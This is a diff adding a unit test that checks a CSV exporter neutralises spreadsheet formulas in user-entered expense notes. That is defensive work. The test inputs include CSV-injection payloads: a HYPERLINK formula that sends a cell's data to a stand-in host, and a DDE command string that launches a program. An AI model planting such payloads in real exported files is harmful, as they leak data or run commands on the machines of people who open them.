@@ -54,4 +54,27 @@ describe("report CSV", () => {
     );
     expect(csv).toBe('Name,Net\r\n"Sara ""S"", Ahmed",8800.5');
   });
+
+  // Sweep ADMW-W2-8: an expense's "What it's for" is the note a teller typed on
+  // the till, and the owner opens this CSV in Excel. Text a spreadsheet would
+  // run is written as text (lib/csv's guard), numbers and money stay numbers.
+  it("never hands a spreadsheet a formula", () => {
+    const cols = [
+      { id: "w", header: "What it's for", value: (r: { w: string; a: number; d: number }) => r.w },
+      { id: "a", header: "Amount", value: (r: { w: string; a: number; d: number }) => r.a, money: true },
+      { id: "d", header: "Days", value: (r: { w: string; a: number; d: number }) => r.d, numeric: true },
+    ];
+    const csv = toCsv(cols, [
+      { w: '=HYPERLINK("https://x.example/?d="&A2,"receipt")', a: -500, d: -5 },
+      { w: "@SUM(A1)", a: 1250, d: 2 },
+      { w: "+20 100 123 4567", a: 0, d: 0 },
+      { w: "-cmd|' /C calc'!A0", a: 0, d: 0 },
+    ]);
+    const cells = csv.split("\r\n").slice(1).map((l) => l.split(",")[0]);
+    expect(cells[0]).toBe('"\'=HYPERLINK(""https://x.example/?d=""&A2')
+    expect(csv).toContain("\r\n'@SUM(A1),12.5,2");
+    expect(csv).toContain("\r\n+20 100 123 4567,0,0");
+    expect(csv).toContain("\r\n'-cmd|' /C calc'!A0,0,0");
+    expect(csv).toContain(",-5,-5");
+  });
 });
